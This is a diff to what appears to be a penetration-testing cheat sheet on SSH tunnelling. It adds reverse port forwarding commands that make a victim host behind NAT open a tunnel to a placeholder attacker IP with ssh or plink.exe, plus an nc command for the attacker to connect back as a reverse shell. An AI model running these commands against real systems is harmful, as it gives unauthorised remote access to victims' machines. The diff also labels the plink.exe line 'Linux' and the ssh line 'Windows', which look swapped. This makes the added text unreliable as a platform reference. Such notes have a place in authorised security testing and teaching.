@@ -11,7 +11,8 @@ Access to local-PC-port, then being forward to tunnel-gateway-port of tunnel-gat
 
 ## Remote / Reverse port forwarding.
 For reverse shell listenner
-* Victim inside NAT: `ssh <remote-attacker-ip> -R <victim-binding-port-in-attacker-host>:<local-victim-host>:<local-victim-port>`
+* **Windows** victim inside NAT: `ssh <remote-attacker-ip> -R <victim-binding-port-in-attacker-host>:<local-victim-host>:<local-victim-port>`
+* **Linux** victim inside NAT: `plink.exe <remote-attacker-ip> -R <victim-binding-port-in-attacker-host>:<local-victim-host>:<local-victim-port> -N`
 * Attacker outside NAT: `nc 127.0.0.1 <victim-binding-port-in-attacker-host>`
 
 ## Dynamic port forwarding
